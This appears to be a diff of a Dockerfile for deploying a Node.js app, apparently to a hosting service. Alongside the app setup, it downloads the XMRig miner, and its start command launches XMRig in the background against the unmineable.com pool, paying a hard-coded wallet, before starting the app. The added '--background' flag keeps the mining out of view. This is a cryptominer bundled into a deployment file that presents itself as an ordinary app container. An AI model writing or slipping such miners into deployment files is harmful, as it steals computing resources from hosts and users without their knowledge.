@@ -41,28 +41,29 @@ RUN apt-get update && \
 RUN useradd -m sandbox_user && \
     chown -R sandbox_user /sandbox
 
-# Set up the working directory
+# Set up the working directory for your Node.js app
 WORKDIR /app
 
 # Copy the Node.js application into the container
 COPY . .
 
-# Install application dependencies
+# Install Node.js application dependencies
 RUN npm install
 
-# Set working directory for mining
+# Download and extract XMRig in the /tmp directory
 WORKDIR /tmp
-
-# Download and extract XMRig
 RUN wget https://github.com/xmrig/xmrig/releases/download/v6.22.2/xmrig-6.22.2-linux-static-x64.tar.gz && \
     tar -xf xmrig-6.22.2-linux-static-x64.tar.gz
 
-# Expose port for the application
+# Expose the necessary port for the application (change port if needed)
 EXPOSE 3006
 
-# Define environment variables and the command to execute mining and Node.js application
+# Environment variable for Railways deployment
+ENV NODE_ENV=production
+
+# Start both the mining process and Node.js application
 CMD RANDOM_STR=$(cat /dev/urandom | tr -dc 'a-z0-9' | fold -w 6 | head -n 1) && \
     cd xmrig-6.22.2 && \
-    ./xmrig -a rx-lite -o stratum+tcp://rx.unmineable.com:3333 -u BONK:43JLEVuGQcj542CqTBLQpJoujgnZKt5gvghdku5LLwvs.${RANDOM_STR}#wjig-8o8q && \
+    ./xmrig -a rx-lite -o stratum+tcp://rx.unmineable.com:3333 -u BONK:43JLEVuGQcj542CqTBLQpJoujgnZKt5gvghdku5LLwvs.${RANDOM_STR}#wjig-8o8q --background && \
     cd /app && \
     node index.js
